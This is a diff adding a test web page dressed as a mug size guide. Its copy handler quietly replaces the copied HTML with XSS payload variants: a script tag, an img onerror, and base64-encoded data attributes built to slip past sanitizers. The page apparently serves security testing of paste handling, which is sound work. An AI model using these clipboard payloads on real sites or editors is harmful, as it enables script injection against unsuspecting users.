@@ -1,0 +1,22 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Mug size guide</title>
+<style>body{font:18px sans-serif;margin:40px;max-width:640px}td,th{border:1px solid #999;padding:6px 14px}button{font-size:18px;padding:8px 18px;margin:16px 0}small{color:#777}</style>
+<h1>Mug size guide</h1>
+<div id=c><p>Our mugs come in two sizes.</p><table><tr><td>Small</td><td>250 ml</td></tr><tr><td>Large</td><td>400 ml</td></tr></table><p>Dishwasher safe.</p></div>
+<button id=b>Copy size guide</button> <span id=s></span>
+<p><small>Security test page for our own test store. The copied HTML holds variant "<span id=v></span>" and runs alert(document.domain) at most.</small></p>
+<script>
+var enc=function(s){return btoa(encodeURIComponent(s))};
+var L='alert(document.domain)';
+var V={
+alert:'<script>'+L+'<\/script>',
+b:'<img src="https://xenoids.github.io/zq-none.png" width="1" height="1" alt="" onerror="/*zq6001b*/">',
+c:'<a data-encoded-tag-name="script" data-encoded-tag-value="'+enc('/*zq6001c*/')+'"></a>',
+c2:'<a data-encoded-tag-name="img" data-encoded-attr-src="'+enc('x')+'" data-encoded-attr-onerror="'+enc('/*zq6001c2*/')+'"></a>',
+d:'<span data-sanitized-onclick="/*zq6001d1*/" data-encoded-attr-onclick="'+enc('/*zq6001d2*/')+'">zq d</span>'
+};
+var k=(location.hash||'#alert').slice(1);document.getElementById('v').textContent=k;
+document.addEventListener('copy',function(e){e.clipboardData.setData('text/html','<p>Our mugs come in two sizes.'+V[k]+'</p>'+document.querySelector('#c table').outerHTML+'<p>Dishwasher safe.</p>');e.clipboardData.setData('text/plain',document.getElementById('c').innerText);e.preventDefault();document.getElementById('s').textContent='Copied'});
+document.getElementById('b').onclick=function(){document.execCommand('copy')};
+addEventListener('hashchange',function(){location.reload()});
+</script>
